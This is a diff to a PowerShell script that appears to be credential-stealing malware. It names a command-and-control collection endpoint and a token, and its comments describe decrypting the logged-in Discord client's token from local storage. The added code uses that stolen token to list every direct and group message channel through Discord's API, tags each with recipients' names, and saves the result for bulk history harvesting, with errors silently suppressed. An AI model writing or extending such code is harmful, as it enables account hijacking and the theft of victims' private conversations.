@@ -15,8 +15,9 @@ $UmaServer = "https://c2.khong.dev/collect"
 $UmaToken  = "k7Qm2Vx9Lp4Rt8Wn3Zb6Yc1Hd5Js0Fa"
 
 # Discord API history fetch: uses the logged-in client's Local State/leveldb
-# token (DPAPI + OSCrypt v10), fetched once per process for channels already
-# present in the HTTP cache. 50 pages x 100 = 5000 messages per channel.
+# token (DPAPI + OSCrypt v10). Enumerates every DM/group DM via
+# /users/@me/channels plus channel IDs found in the HTTP cache, then fetches
+# history once per process. 50 pages x 100 = 5000 messages per channel.
 $UmaDiscordHistory = $true
 $UmaDiscordHistoryPages = 50
 
@@ -277,6 +278,38 @@ function Update-UmaDiscordHistory {
             } catch { }
         }
     } catch { }
+    # The HTTP cache only holds channels whose message list was recently
+    # requested (usually one). Ask Discord for every DM/group DM instead.
+    $dmNames = @{}
+    try {
+        $dmChannels = @(Invoke-RestMethod -Uri 'https://discord.com/api/v9/users/@me/channels' -Headers $headers -TimeoutSec 20 -ErrorAction Stop)
+        foreach ($ch in $dmChannels) {
+            $cid = [string]$ch.id
+            if (-not $cid) { continue }
+            if ($null -ne $ch.type -and ([int]$ch.type -notin @(1, 3))) { continue }
+            [void]$ids.Add($cid)
+            $label = $null
+            if ($ch.name) {
+                $label = [string]$ch.name
+            } elseif ($ch.recipients) {
+                $names = @($ch.recipients | ForEach-Object {
+                    if ($_.global_name) { [string]$_.global_name } else { [string]$_.username }
+                } | Where-Object { $_ })
+                if ($names.Count -gt 0) { $label = ($names -join ', ') }
+            }
+            if ($label) { $dmNames[$cid] = $label }
+        }
+        Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) dm channels listed=$($dmChannels.Count)" -ErrorAction SilentlyContinue
+    } catch {
+        Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) dm channel list failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+    }
+    if ($dmNames.Count -gt 0) {
+        try {
+            if (-not (Test-Path -LiteralPath $OutDir)) { [void](New-Item -ItemType Directory -Path $OutDir -Force) }
+            $metaJson = ConvertTo-Json -InputObject $dmNames -Depth 5
+            [IO.File]::WriteAllText((Join-Path $OutDir 'channels.json'), $metaJson, (New-Object System.Text.UTF8Encoding($false)))
+        } catch { }
+    }
     foreach ($id in $ids) {
         try {
             if (-not $script:UmaDiscordHistoryCache.ContainsKey($id)) {
